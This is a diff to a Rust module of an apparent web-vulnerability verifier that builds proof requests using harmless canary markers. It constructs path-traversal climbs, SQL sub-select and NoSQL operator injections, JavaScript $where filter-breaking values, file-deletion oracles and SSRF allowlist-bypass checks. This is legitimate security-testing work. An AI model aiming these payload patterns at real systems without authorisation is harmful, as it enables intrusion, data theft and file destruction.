@@ -4,8 +4,12 @@
 //! value through the sink's interpreter, read a planted marker file, write a marker file, or call a
 //! marker service — so a hit is unambiguous and leaves nothing behind but the marker.
 
-use super::plan::{DocEnvelope, Entry, Envelope, Method, Probe, ProtoPollution};
+use super::nested;
+use super::page_input::{self, PageInput};
+use super::plan::{DocEnvelope, Entry, Envelope, Method, Probe, ProtoPollution, TextWrap, Through};
+use super::test_content::percent_decoded;
 use jss_core::VulnClass;
+use jss_core::loose_check::{Asks, LooseCheck, Place};
 
 /// The harmless value every non-payload envelope member is filled with, so a handler's early
 /// presence guard (`!obj.from`) passes while the proof still rides the one payload-bearing member.
@@ -57,6 +61,14 @@ pub const PLANTED_IMAGE_PNG: &[u8] = &[
     0x0f, 0x00, 0x04, 0x85, 0x01, 0x80, 0x84, 0xa9, 0x8c, 0x21, 0x00, 0x00, 0x00, 0x00, 0x49, 0x45,
     0x4e, 0x44, 0xae, 0x42, 0x60, 0x82,
 ];
+
+/// A file-name ending (or none) that can neither leave its folder nor end a quoted shell word.
+fn safe_file_ending(ending: &str) -> bool {
+    ending.len() <= 64
+        && ending
+            .bytes()
+            .all(|byte| byte.is_ascii_alphanumeric() || matches!(byte, b'_' | b'-' | b'.'))
+}
 
 /// A per-run marker. Everything a payload does is tagged with `token`, so a reproduction is told
 /// from the app's normal behavior by the token alone.
@@ -165,6 +177,61 @@ impl Canary {
         format!("/tmp/{PLANTED_DIR}")
     }
 
+    /// Whether `path` is one of this verifier's own marker files: the text or the image canary, bare
+    /// or with whatever ending a handler appends to it (`.log`, `.min.map`). [`PLANTED_SUFFIXES`] are
+    /// only the endings planted ahead of time; the planner reads others from the handler's source.
+    /// The ending must stay in the marker's own folder and be safe in a quoted shell word, and the
+    /// canary *directory*, whose name also starts like the text canary, is not a file.
+    pub fn is_marker_file(&self, path: &str) -> bool {
+        path != self.planted_dir()
+            && (self.is_marker_image(path)
+                || path
+                    .strip_prefix(&self.planted_file())
+                    .is_some_and(safe_file_ending))
+    }
+
+    /// Whether `path` is the image canary, bare or with an ending: it holds a real image there too.
+    fn is_marker_image(&self, path: &str) -> bool {
+        path.strip_prefix(&self.planted_image_file())
+            .is_some_and(safe_file_ending)
+    }
+
+    /// Whether the app starts with this marker file in place.
+    pub fn is_planted_at_start(&self, path: &str) -> bool {
+        path == self.planted_image_file() || self.planted_files().iter().any(|file| file == path)
+    }
+
+    /// What the read oracle's fixture at `path` holds, or `None` for a path that is not one of this
+    /// verifier's own: a marker file ([`Self::is_marker_file`]), or a file below the canary directory.
+    pub fn fixture_contents(&self, path: &str) -> Option<Vec<u8>> {
+        if self.is_marker_image(path) {
+            return Some(PLANTED_IMAGE_PNG.to_vec());
+        }
+        if self.is_marker_file(path) {
+            return Some(self.planted_json_string().into_bytes());
+        }
+        let below = path.strip_prefix(&format!("{}/", self.planted_dir()))?;
+        let safe = below.len() <= 256
+            && below.split('/').all(|part| {
+                !part.is_empty()
+                    && part != "."
+                    && part != ".."
+                    && part.bytes().all(|byte| {
+                        byte.is_ascii_alphanumeric() || matches!(byte, b'_' | b'-' | b'.')
+                    })
+            });
+        safe.then(|| self.planted_dir_document().into_bytes())
+    }
+
+    /// Whether the planted file can lie where an app looks that puts `name` behind the value.
+    pub fn lies_before(&self, name: &str) -> bool {
+        let value = match name.starts_with('/') {
+            true => self.planted_dir(),
+            false => self.planted_file(),
+        };
+        self.fixture_contents(&format!("{value}{name}")).is_some()
+    }
+
     /// The JSON document planted at `<planted_dir>/<suffix>`: the token under common field names a
     /// handler might reflect, so it surfaces whether the sink echoes the bytes raw or parses the
     /// file and renders one of its fields. The content is always valid JSON (survives a `JSON.parse`)
@@ -198,6 +265,15 @@ impl Canary {
     /// satisfying a directory-listing probe merely by returning the shared canary document.
     pub fn listing_token(&self, nonce: u32) -> String {
         format!("{}-listing-{nonce}", self.token)
+    }
+
+    /// Which look at the app the entry name `token` belongs to, when it is one of the first `newest`.
+    /// A finding is looked at a second time, under another number, and the request of the first proof
+    /// is the one that is replayed for a fix.
+    pub fn listing_nonce(&self, token: &str, newest: u32) -> Option<u32> {
+        (0..=newest)
+            .rev()
+            .find(|nonce| token == self.listing_token(*nonce))
     }
 
     /// The marker service URL a request-payload is aimed at, carrying the probe's token in its
@@ -291,10 +367,9 @@ pub enum Signal {
     /// An upload named `name` (an `.html` or `.svg` the request chose) came back from the app's
     /// own origin as a page or an image a browser renders, carrying `marker`.
     ServedUpload { name: String, marker: String },
-    /// A token the run forged (signed with the secret the code holds, or unsigned) got past the
-    /// route's check, while the same request without a token, and with `wrong` (a token signed
-    /// with another secret) in its place, were refused.
-    ForgedTokenAccepted { wrong: String },
+    /// This token, which the run forged, got past the route's check, while the same request without
+    /// a token, and with the token signed wrongly in its place, were refused.
+    ForgedTokenAccepted(Box<super::forging::Token>),
     /// The response granted this per-run foreign origin (`Access-Control-Allow-Origin` echoed it
     /// exactly) together with `Access-Control-Allow-Credentials: true`: a page there reads it
     /// with the user's cookies.
@@ -335,6 +410,20 @@ pub struct Attempt {
     pub body: Option<String>,
     pub headers: Vec<(String, String)>,
     pub signal: Signal,
+}
+
+/// Puts each payload into the literal text the handler's pattern asks for around its input. A URL
+/// is often requested exactly as it was sent, though: a pattern that reads parts out of it for
+/// something else (`url.match(/videos\.example\/(\w+)/)` for one platform's API, `fetch(url)` for
+/// all the rest) asks nothing of the value that is fetched, and inside that text it is no URL any
+/// more. For a request forgery the bare values therefore follow the wrapped ones: after them, so
+/// that a handler which does cut its URL out of that text gets the same requests first.
+fn wrap_payloads(wrap: &TextWrap, class: VulnClass, payloads: &mut Vec<(String, Signal)>) {
+    let bare = (class == VulnClass::Ssrf).then(|| payloads.clone());
+    for (value, _) in payloads.iter_mut() {
+        *value = format!("{}{value}{}", wrap.prefix, wrap.suffix);
+    }
+    payloads.extend(bare.into_iter().flatten());
 }
 
 /// Every request worth sending for a probe. Several payloads per finding (an unknown directory
@@ -417,9 +506,7 @@ pub(super) fn attempts_preferred_with_effect(
     // The handler requires a literal delimiter immediately around the tainted value itself before
     // it reaches the sink (a hand-rolled wrap convention; see [`super::plan::TextWrap`]).
     if let Some(wrap) = &probe.text_wrap {
-        for (value, _) in payloads.iter_mut() {
-            *value = format!("{}{}{}", wrap.prefix, value, wrap.suffix);
-        }
+        wrap_payloads(wrap, probe.class, &mut payloads);
     }
     // The handler base64-decodes its tainted input into a raw string the sink consumes directly
     // (`eval(Buffer.from(c, 'base64').toString())`), so the raw payload never reaches the sink as
@@ -434,6 +521,17 @@ pub(super) fn attempts_preferred_with_effect(
     let mut rest: Vec<Attempt> = payloads
         .into_iter()
         .flat_map(|(value, signal)| {
+            if let Some(document) = uploaded(probe) {
+                // The payload is what the file holds.
+                let fields = document.fields.iter();
+                return fields
+                    .map(|field| {
+                        let mut probe = probe.clone();
+                        probe.entry = Entry::Body(Some(field.clone()));
+                        place(&probe, verb, &value, signal.clone())
+                    })
+                    .collect();
+            }
             if probe.class == VulnClass::Xxe && probe.entry == Entry::Body(None) {
                 return xml_body_attempts(probe, verb, &value, &signal);
             }
@@ -744,7 +842,7 @@ pub fn attempt_profile(probe: &Probe, attempt: &Attempt, canary: &Canary) -> Opt
         Signal::InheritedMember { .. } => Some("inherited-member"),
         Signal::PersistedFields { .. } => Some("persisted-fields"),
         Signal::ServedUpload { .. } => Some("served-upload"),
-        Signal::ForgedTokenAccepted { .. } => Some("forged-token"),
+        Signal::ForgedTokenAccepted(_) => Some("forged-token"),
         Signal::ComputedResponse { .. } => Some("computed-response"),
         Signal::FileWritten(_) => Some("file-effect"),
         Signal::Base64FileRead { .. } => Some("sensitive-file"),
@@ -752,11 +850,10 @@ pub fn attempt_profile(probe: &Probe, attempt: &Attempt, canary: &Canary) -> Opt
         Signal::ResponseContains(_) => Some("sensitive-file"),
         Signal::InResponse => Some("response-canary"),
         Signal::ServiceReached(_) if probe.class == VulnClass::Ssrf => {
-            if probe
-                .allow_tokens
-                .iter()
-                .any(|token| attempt_contains(attempt, token))
-            {
+            let listed = probe.loose_check.iter().flat_map(|check| &check.entries);
+            if probe.allow_tokens.iter().chain(listed).any(|token| {
+                attempt_contains(attempt, token) || attempt_contains(attempt, &encode(token))
+            }) {
                 Some("ssrf-allowlist-bypass")
             } else if canary
                 .callback_host()
@@ -885,6 +982,9 @@ pub struct ReadOracle {
     pub absent_value: String,
     pub absent_sub: Attempt,
     pub absent_sub_value: String,
+    /// The marker file by its bare name, without a way out of any folder: see
+    /// [`super::sandbox::Session::try_read_oracle`]. `None` where no marker file is asked for.
+    pub bare: Option<(Attempt, String)>,
     pub proof: ReadOracleProof,
     /// Where the three values entered the request, so a variant of them can enter it the same way.
     placement: OraclePlacement,
@@ -892,6 +992,18 @@ pub struct ReadOracle {
     /// normal traversal payloads fail, so an unconstrained endpoint is not charged dozens of
     /// three-request differentials before trying its ordinary encoded climb.
     pub deferred: bool,
+}
+
+impl ReadOracle {
+    /// The name that the app puts behind the value on its way to the planted file.
+    pub fn behind(&self) -> Option<&str> {
+        let ReadOracleProof::CraftedFixture { effective_path, .. } = &self.proof else {
+            return None;
+        };
+        let value = self.present_value.trim_start_matches("../");
+        let name = effective_path.trim_start_matches('/').strip_prefix(value)?;
+        (!name.is_empty()).then_some(name)
+    }
 }
 
 /// Builds the read-oracle candidates for a path-traversal probe, each to be tried until one shows
@@ -960,6 +1072,7 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
                     absent_value,
                     absent_sub,
                     absent_sub_value,
+                    bare: None,
                     proof: ReadOracleProof::SensitiveFile {
                         path: path.to_owned(),
                     },
@@ -1001,6 +1114,7 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
                     absent_value,
                     absent_sub,
                     absent_sub_value,
+                    bare: bare_marker(probe, &spec, &present_value),
                     proof: ReadOracleProof::CraftedFixture {
                         effective_path: present_value.clone(),
                         constraint: Some(format!(
@@ -1032,6 +1146,7 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
                 absent_value,
                 absent_sub,
                 absent_sub_value,
+                bare: bare_marker(probe, &spec, present_name),
                 proof: ReadOracleProof::CraftedFixture {
                     effective_path: match (&probe.read_suffix, &probe.read_filename_suffix) {
                         (Some(suffix), _) => format!("/{present_name}/{suffix}"),
@@ -1056,6 +1171,15 @@ pub fn read_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<ReadOracle
         }
     }
     out
+}
+
+/// The marker file `name` (`tmp/jss-canary-read`) as an app names a file of its own folder.
+fn bare_marker(probe: &Probe, spec: &OraclePlacement, name: &str) -> Option<(Attempt, String)> {
+    let bare = name
+        .trim_start_matches('/')
+        .strip_prefix("tmp/")?
+        .to_owned();
+    Some((place_oracle(probe, spec, &bare)?, bare))
 }
 
 /// Where a path-traversal payload enters the request: the probe's own entry, or — for a sink whose
@@ -1087,6 +1211,7 @@ pub fn absolute_read_variant(probe: &Probe, oracle: &ReadOracle) -> Option<ReadO
         absent_value,
         absent_sub: place_oracle(probe, &oracle.placement, &absent_sub_value)?,
         absent_sub_value,
+        bare: oracle.bare.clone(),
         proof: oracle.proof.clone(),
         placement: oracle.placement.clone(),
         deferred: oracle.deferred,
@@ -1139,19 +1264,46 @@ fn url_query_targets(probe: &Probe) -> Vec<(String, String)> {
 }
 
 /// The requests and planted paths that prove a removal sink (`fs.unlink`, `fs.rm`, …) opens an
-/// attacker-controlled path outside the base directory: a `target` file planted outside the base that
-/// `present` climbs to and asks the handler to remove, and a `control` file planted alongside it that
-/// the request never names. A vulnerable handler removes `target` (it disappears) while `control`
-/// survives; a handler that confines the path removes neither.
+/// attacker-controlled path outside the base directory: targets planted outside the base that the
+/// requests climb to and ask the handler to remove, and a `control` file planted alongside them that
+/// no request names. A vulnerable handler removes a target (it disappears) while `control` survives; a
+/// handler that confines the path removes neither.
 pub struct DeleteOracle {
-    pub present: Attempt,
-    /// The directory to create before planting, holding both planted files.
+    /// One request for the file, then one for the folder.
+    pub present: Vec<Attempt>,
+    /// The directory to create before planting, holding all that is planted.
     pub dir: String,
-    /// The out-of-base file the traversal targets; must disappear after the request.
-    pub target_path: String,
-    /// A sibling file planted alongside the target but never named by the request; must survive.
+    /// What may disappear, outside the base.
+    pub targets: Vec<Planted>,
+    /// A sibling file planted alongside the targets but never named by a request; must survive.
     pub control_path: String,
 }
+
+/// An entry that is planted to be removed.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct Planted {
+    pub path: String,
+    pub folder: bool,
+}
+
+/// Endings that code appends to a name before it removes the file (`${id}.json`).
+const ENDINGS: [&str; 16] = [
+    ".json", ".md", ".txt", ".yaml", ".yml", ".html", ".js", ".ts", ".csv", ".log", ".xml", ".db",
+    ".pdf", ".png", ".jpg", ".zip",
+];
+
+/// Files by which code recognises a folder of its own before it removes it.
+pub const MANIFESTS: [&str; 9] = [
+    "package.json",
+    "manifest.json",
+    "plugin.json",
+    "config.json",
+    "metadata.json",
+    "meta.json",
+    "index.json",
+    "SKILL.md",
+    "README.md",
+];
 
 /// Builds the removal oracle for a path-traversal probe whose sink deletes its argument, or `None`
 /// for an entry with no placeable path segment. The target sits outside the application's base
@@ -1163,7 +1315,9 @@ pub fn delete_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Option<Delet
         return None;
     }
     let unique = format!("jss-del-{}-{nonce}", canary.token);
-    let dir = format!("/tmp/{PLANTED_DIR}/{unique}");
+    // A rename does not go from one file system to another, and `/tmp` often is one of its own.
+    let top = if probe.creates { "var/tmp" } else { "tmp" };
+    let dir = format!("/{top}/{PLANTED_DIR}/{unique}");
     let climb = "../".repeat(12);
     // A removal that enumerates children of the tainted directory (`for (const f of
     // fs.readdirSync(dir)) fs.unlinkSync(dir + '/' + f)`): the tainted value climbs to the directory,
@@ -1190,12 +1344,15 @@ pub fn delete_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Option<Delet
         // listed and survives whether or not the handler confines the path.
         let target_path = format!("{enumerated_dir}/jss-del-target{filter}");
         let control_path = format!("{dir}/jss-del-keep");
-        let present_value = format!("{climb}tmp/{PLANTED_DIR}/{unique}");
+        let present_value = format!("{climb}{top}/{PLANTED_DIR}/{unique}");
         let present = place_traversal(&place_probe, &present_value)?;
         return Some(DeleteOracle {
-            present,
+            present: vec![present],
             dir: enumerated_dir,
-            target_path,
+            targets: vec![Planted {
+                path: target_path,
+                folder: probe.removes_dir,
+            }],
             control_path,
         });
     }
@@ -1222,30 +1379,42 @@ pub fn delete_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Option<Delet
         }
         let suffix = segments.join("/");
         (
-            format!("{climb}tmp/{PLANTED_DIR}/{unique}"),
+            format!("{climb}{top}/{PLANTED_DIR}/{unique}"),
             format!("{dir}/{suffix}"),
             probe,
         )
     } else {
         match &probe.read_suffix {
             Some(suffix) => (
-                format!("{climb}tmp/{PLANTED_DIR}/{unique}"),
+                format!("{climb}{top}/{PLANTED_DIR}/{unique}"),
                 format!("{dir}/{}", suffix.trim_start_matches('/')),
                 probe.clone(),
             ),
             None => (
-                format!("{climb}tmp/{PLANTED_DIR}/{unique}/target"),
+                format!("{climb}{top}/{PLANTED_DIR}/{unique}/target"),
                 format!("{dir}/target"),
                 probe.clone(),
             ),
         }
     };
     let control_path = format!("{dir}/jss-del-keep");
-    let present = place_traversal(&place_probe, &present_value)?;
+    let mut present = vec![place_traversal(&place_probe, &present_value)?];
+    let planted = |path: String, folder: bool| Planted { path, folder };
+    let mut targets = vec![planted(target_path, probe.removes_dir)];
+    // The value names the entry itself. The code may append an ending to it, and it may remove only a
+    // folder (`if (!stat.isDirectory()) return`).
+    if probe.appended_fields.is_empty() && probe.read_suffix.is_none() && !probe.removes_dir {
+        let mined = probe.read_filename_suffix.as_deref();
+        let endings = mined.into_iter().chain(ENDINGS);
+        targets.extend(endings.map(|ending| planted(format!("{dir}/target{ending}"), false)));
+        let folder = format!("{climb}{top}/{PLANTED_DIR}/{unique}/folder");
+        present.extend(place_traversal(&place_probe, &folder));
+        targets.push(planted(format!("{dir}/folder"), true));
+    }
     Some(DeleteOracle {
         present,
         dir,
-        target_path,
+        targets,
         control_path,
     })
 }
@@ -1281,11 +1450,13 @@ pub fn create_oracle(probe: &Probe, canary: &Canary, nonce: u32) -> Option<Creat
         return None;
     }
     let unique = format!("jss-mk-{}-{nonce}", canary.token);
-    let dir = format!("/tmp/{PLANTED_DIR}/{unique}");
-    let control = format!("/tmp/{PLANTED_DIR}/{unique}-keep");
+    // A rename does not go from one file system to another, and `/tmp` often is one of its own.
+    let top = if probe.removes { "var/tmp" } else { "tmp" };
+    let dir = format!("/{top}/{PLANTED_DIR}/{unique}");
+    let control = format!("/{top}/{PLANTED_DIR}/{unique}-keep");
     let climb = "../".repeat(12);
-    let to_dir = format!("{climb}tmp/{PLANTED_DIR}/{unique}");
-    let to_leaf = format!("{climb}tmp/{PLANTED_DIR}/{unique}/jss-mk-leaf");
+    let to_dir = format!("{climb}{top}/{PLANTED_DIR}/{unique}");
+    let to_leaf = format!("{climb}{top}/{PLANTED_DIR}/{unique}/jss-mk-leaf");
     let present: Vec<Attempt> = [to_dir, to_leaf]
         .into_iter()
         .filter_map(|value| place_traversal(probe, &value))
@@ -1399,7 +1570,7 @@ fn place_traversal(probe: &Probe, value: &str) -> Option<Attempt> {
 
 /// A SQL-injection differential: the injecting request (`positive`), a request with a plain,
 /// non-injecting identifier in the same place (`negative`), and `computed` — a value the database can
-/// only produce by evaluating the injected sub-select's string concatenation, absent from the request
+/// only produce by evaluating the injected sub-select's multiplication, absent from the request
 /// text. The injection is proved when `computed` surfaces in the positive response but not the negative
 /// one: a bound parameter can never introduce a computed column, so its appearance means the
 /// statement's meaning changed, and the negative control rules out an unrelated coincidence.
@@ -1414,20 +1585,21 @@ pub struct SqlCase {
 /// an identifier-position injection the planner mapped (see [`Probe::sql`]). The injecting value is a
 /// sub-select aliasing every column the surrounding statements reference: filter columns (equality-
 /// matched) carry a sentinel the request also binds, so the statement's `WHERE` matches; value columns
-/// carry `'<a>'||'<b>'`, which the database concatenates to a token absent from the request text. The
+/// carry `'<a>'||(<b>*<c>)`, which the database turns into a token absent from the request text. Two
+/// texts to join would not do: a page that shows the value without its signs joins them as well. The
 /// negative control sends a plain identifier instead, so it cannot produce that token.
 pub fn sql_cases(probe: &Probe, canary: &Canary, nonce: u32) -> Option<SqlCase> {
     let plan = probe.sql.as_ref()?;
     let first = format!("jssqli{}", canary.token);
-    let second = format!("z{nonce}");
-    let computed = format!("{first}{second}");
+    let (a, b) = (48_271, 10_007 + u64::from(nonce));
+    let computed = format!("{first}{}", a * b);
     let sentinel = format!("jsssent{nonce}");
     let mut parts = Vec::new();
     for col in &plan.columns {
         if col.filter {
             parts.push(format!("'{sentinel}' as {}", col.name));
         } else {
-            parts.push(format!("'{first}'||'{second}' as {}", col.name));
+            parts.push(format!("'{first}'||({a}*{b}) as {}", col.name));
         }
     }
     let injection = format!("(select {})", parts.join(", "));
@@ -1457,7 +1629,7 @@ fn place_sql(probe: &Probe, value: &str, body_fields: &[String], sentinel: &str)
         }
         Entry::Query(name) => {
             let sep = if target.contains('?') { '&' } else { '?' };
-            target = format!("{target}{sep}{}={}", encode(name), encode(value));
+            target = format!("{target}{sep}{}", in_query(name, value));
         }
         Entry::Body(name) => {
             // A whole-body source (`req.body`) leaves the entry field unnamed; the table identifier the
@@ -1568,6 +1740,20 @@ pub fn sql_blind_reproduced(
     let fa = strip(falsy_a);
     let fb = strip(falsy_b);
     t != fa && t != fb && fa == fb
+}
+
+/// Whether the difference comes from the condition: asked four more times in turns, the request with
+/// the false one gives `falsy` and the one with the true one never does. A page that shows one of two
+/// texts by chance passes the first three requests one time in four.
+pub fn sql_difference_stays(
+    mut ask: impl FnMut(bool) -> Option<String>,
+    falsy: &str,
+    volatile: &[String],
+) -> bool {
+    (0..4).all(|_| match (ask(false), ask(true)) {
+        (Some(no), Some(yes)) => sql_blind_reproduced(&yes, falsy, &no, volatile),
+        _ => false,
+    })
 }
 
 /// A destructive table-identifier SQL-injection oracle (see [`SqlPlan::delete`]): canary table names
@@ -1767,7 +1953,7 @@ pub fn nosql_cases(probe: &Probe, canary: &Canary, nonce: u32) -> Vec<NosqlCase>
         let id_base = id_origin.wrapping_add((index as u64) * 10);
         match &probe.entry {
             Entry::Query(_) => nosql_query_case(probe, field, &absent),
-            _ => nosql_body_case(probe, &primary, field, &absent, id_base),
+            _ => nosql_body_case(probe, field, &absent, id_base),
         }
     }));
     cases
@@ -1789,84 +1975,149 @@ fn nosql_absent_token(canary: &Canary, nonce: u32) -> String {
     out
 }
 
-fn nosql_body_case(
+/// The request of a [`NosqlCase`] with another value in its field: an operator object, or a text. `turn` tells the
+/// requests of one proof apart, where the handler stores the other fields under a unique key.
+pub fn nosql_question(
     probe: &Probe,
-    primary: &Option<String>,
     field: &str,
-    absent: &str,
-    id_base: u64,
-) -> NosqlCase {
+    value: &serde_json::Value,
+    nonce: u32,
+    turn: u64,
+) -> (Attempt, String) {
+    let identity = 900_000_000 + u64::from(nonce) * 1000 + turn;
+    let operator = value.as_object().and_then(|it| it.iter().next());
+    let attempt = match (&probe.entry, &probe.body_query_override) {
+        (_, Some(filler)) => {
+            let (operator, value) = operator.map_or(("$eq", value), |(name, it)| (name, it));
+            nosql_override_attempt(probe, field, filler, operator, value.clone())
+        }
+        (Entry::Query(_), None) => match operator {
+            Some((operator, value)) => nosql_query_attempt(probe, field, |name| {
+                operator_in_query(name, operator, value.clone())
+            }),
+            None => nosql_query_attempt(probe, field, |name| {
+                in_query(name, value.as_str().unwrap_or_default())
+            }),
+        },
+        _ => nosql_body_attempt(probe, field, &value.to_string(), identity),
+    };
+    (attempt, identity.to_string())
+}
+
+/// A request whose value ends the comparison before it in the JavaScript of a store's filter
+/// (`find({ $where: 'this.a == ' + id })`) and adds a condition of its own, and that value. `quote` is the one
+/// that the value stands in. An array is equal to its only element as text in JavaScript alone: a database that
+/// takes the value as text, or an SQL statement elsewhere in the route, makes no difference of it.
+pub fn filter_code_attempt(
+    probe: &Probe,
+    quote: Option<char>,
+    number: u32,
+    holds: bool,
+) -> (Attempt, String) {
+    let other = number + u32::from(!holds);
+    let value = match quote {
+        Some(quote) => format!("{quote}||[{number}]=={quote}{other}"),
+        None => format!("0||[{number}]=={other}"),
+    };
+    let verb = probe.method.verb(&probe.entry);
+    let attempt = place(probe, verb, &value, Signal::InResponse);
+    (attempt, value)
+}
+
+/// An answer without the operator objects, times, and `own` texts of the request that it repeats.
+pub fn nosql_answer(body: &str, own: &[&str]) -> String {
+    let plain = normalize_nosql_echo(body, "");
+    own.iter()
+        .filter(|text| !text.is_empty())
+        .fold(plain, |plain, text| plain.replace(text, "<own>"))
+}
+
+fn nosql_has_unique_identity(probe: &Probe, field: &str) -> bool {
+    let primary = match &probe.entry {
+        Entry::Query(name) | Entry::Body(Some(name)) => Some(name),
+        _ => None,
+    };
+    probe.nosql_inserts_before_sink
+        && (probe.siblings.iter().any(|(key, value)| {
+            key != field && value == ENVELOPE_PLACEHOLDER && nosql_identity_sibling(key)
+        }) || primary.is_some_and(|name| name != field && nosql_identity_sibling(name)))
+}
+
+fn nosql_body_attempt(probe: &Probe, field: &str, operator: &str, identity: u64) -> Attempt {
     let verb = probe.method.verb(&Entry::Body(None));
+    let primary = match &probe.entry {
+        Entry::Query(name) | Entry::Body(Some(name)) => Some(name),
+        _ => None,
+    };
     // When the handler iterates this field and queries each element (`for (const d of device_names)
     // findOne({ name: d })`), the operator is the per-element filter and the field must stay an array
     // (an `.isArray()` validator rejects a bare operator object outright). Ride the operator inside a
     // one-element array for the iterated field only; other probed field names keep the direct form.
-    let wrap_array = probe.array_element && primary.as_deref() == Some(field);
-    let has_unique_identity = probe.nosql_inserts_before_sink
-        && (probe.siblings.iter().any(|(key, value)| {
-            key != field && value == ENVELOPE_PLACEHOLDER && nosql_identity_sibling(key)
-        }) || primary
-            .as_ref()
-            .is_some_and(|name| name != field && nosql_identity_sibling(name)));
-    let body = |operator: String, identity: u64| {
-        let primary_operator = if wrap_array {
-            format!("[{operator}]")
-        } else {
-            operator.clone()
-        };
-        let mut members = probe.siblings.clone();
-        if let Some(name) = primary
-            && name != field
-            && members.iter().all(|(key, _)| key != name)
-        {
-            members.push((name.clone(), ENVELOPE_PLACEHOLDER.to_owned()));
-        }
-        members.retain(|(key, _)| key != field);
-        let mut obj = format!("{{\"{}\":{primary_operator}", json_escape(field));
-        for (key, value) in &members {
-            // An unconstrained generic filler becomes a per-probe-unique numeric value: a
-            // registration-style handler that inserts the request under a unique key (`username`) then
-            // gets a distinct key on each of the three probes instead of colliding, and a numeric
-            // field (`coin: Number`) casts cleanly from the digits. A constrained filler (a validator
-            // type, an equality-guarded literal) is kept verbatim so its guard still passes. For a
-            // document-filtering sink the opposite is needed: the sibling is ANDed into the query, so
-            // it must stay one constant string across all three probes (and match the seeded record)
-            // and remain a string the handler can call `.toLowerCase()`/`.trim()` on, never a number.
-            let (value, raw_operator) = if value == NOSQL_OPERATOR_PLACEHOLDER {
-                (operator.clone(), true)
-            } else if probe.nosql_inserts_before_sink
-                && value == "jsspector"
-                && nosql_identity_sibling(key)
-            {
-                (format!("jsspector-{identity}"), false)
-            } else if value == ENVELOPE_PLACEHOLDER {
-                if (probe.nosql_lookup && !probe.nosql_inserts_before_sink) || has_unique_identity {
-                    (ENVELOPE_PLACEHOLDER.to_owned(), false)
-                } else {
-                    (identity.to_string(), false)
-                }
-            } else {
-                (value.clone(), false)
-            };
-            obj.push_str(&format!(
-                ",\"{}\":{}",
-                json_escape(key),
-                if raw_operator {
-                    value
-                } else {
-                    json_member_value(&value)
-                }
-            ));
-        }
-        obj.push('}');
-        Attempt {
-            verb,
-            target: fill_remaining(&probe.path, &probe.path_fillers),
-            body: Some(obj),
-            headers: vec![("Content-Type".to_owned(), "application/json".to_owned())],
-            signal: Signal::InResponse,
-        }
+    let wrap_array = probe.array_element && primary.is_some_and(|name| name == field);
+    let has_unique_identity = nosql_has_unique_identity(probe, field);
+    let primary_operator = if wrap_array {
+        format!("[{operator}]")
+    } else {
+        operator.to_owned()
     };
+    let mut members = probe.siblings.clone();
+    if let Some(name) = primary
+        && name != field
+        && members.iter().all(|(key, _)| key != name)
+    {
+        members.push((name.clone(), ENVELOPE_PLACEHOLDER.to_owned()));
+    }
+    members.retain(|(key, _)| key != field);
+    let mut obj = format!("{{\"{}\":{primary_operator}", json_escape(field));
+    for (key, value) in &members {
+        // An unconstrained generic filler becomes a per-probe-unique numeric value: a
+        // registration-style handler that inserts the request under a unique key (`username`) then
+        // gets a distinct key on each of the three probes instead of colliding, and a numeric
+        // field (`coin: Number`) casts cleanly from the digits. A constrained filler (a validator
+        // type, an equality-guarded literal) is kept verbatim so its guard still passes. For a
+        // document-filtering sink the opposite is needed: the sibling is ANDed into the query, so
+        // it must stay one constant string across all three probes (and match the seeded record)
+        // and remain a string the handler can call `.toLowerCase()`/`.trim()` on, never a number.
+        let (value, raw_operator) = if value == NOSQL_OPERATOR_PLACEHOLDER {
+            (operator.to_owned(), true)
+        } else if probe.nosql_inserts_before_sink
+            && value == "jsspector"
+            && nosql_identity_sibling(key)
+        {
+            (format!("jsspector-{identity}"), false)
+        } else if value == ENVELOPE_PLACEHOLDER {
+            if (probe.nosql_lookup && !probe.nosql_inserts_before_sink) || has_unique_identity {
+                (ENVELOPE_PLACEHOLDER.to_owned(), false)
+            } else {
+                (identity.to_string(), false)
+            }
+        } else {
+            (value.clone(), false)
+        };
+        obj.push_str(&format!(
+            ",\"{}\":{}",
+            json_escape(key),
+            if raw_operator {
+                value
+            } else {
+                json_member_value(&value)
+            }
+        ));
+    }
+    obj.push('}');
+    Attempt {
+        verb,
+        target: fill_remaining(&probe.path, &probe.path_fillers),
+        body: Some(nested::in_place(obj)),
+        headers: vec![("Content-Type".to_owned(), "application/json".to_owned())],
+        signal: Signal::InResponse,
+    }
+}
+
+fn nosql_body_case(probe: &Probe, field: &str, absent: &str, id_base: u64) -> NosqlCase {
+    let has_unique_identity = nosql_has_unique_identity(probe, field);
+    let body =
+        |operator: String, identity: u64| nosql_body_attempt(probe, field, &operator, identity);
     NosqlCase {
         field: field.to_owned(),
         match_all: body(
@@ -1906,35 +2157,41 @@ fn nosql_identity_sibling(key: &str) -> bool {
 
 /// Place MongoDB operators in the query parameter actually consumed by a query-sourced sink.
 fn nosql_query_case(probe: &Probe, field: &str, absent: &str) -> NosqlCase {
-    let verb = probe.method.verb(&Entry::Query(field.to_owned()));
-    let attempt = |operator: String| {
-        let mut target = fill_remaining(&probe.path, &probe.path_fillers);
-        let sep = if target.contains('?') { '&' } else { '?' };
-        target.push_str(&format!("{sep}{}{operator}", encode(field)));
-        for (key, value) in &probe.siblings {
-            // A sibling of the same name would turn the operator object into a mixed array/object and
-            // hide the operator; the probed field carries the operator, so skip any sibling colliding
-            // with it.
-            if key == field {
-                continue;
-            }
-            target.push_str(&format!("&{}={}", encode(key), encode(value)));
-        }
-        Attempt {
-            verb,
-            target,
-            body: None,
-            headers: Vec::new(),
-            signal: Signal::InResponse,
-        }
+    let attempt = |operator: &str, value: serde_json::Value| {
+        nosql_query_attempt(probe, field, |name| {
+            operator_in_query(name, operator, value.clone())
+        })
     };
     NosqlCase {
         field: field.to_owned(),
-        match_all: attempt(format!("[$ne]={}", encode(absent))),
-        match_none_eq: attempt(format!("[$eq]={}", encode(absent))),
-        match_none_in: attempt(format!("[$in][]={}", encode(absent))),
+        match_all: attempt("$ne", absent.into()),
+        match_none_eq: attempt("$eq", absent.into()),
+        match_none_in: attempt("$in", serde_json::json!([absent])),
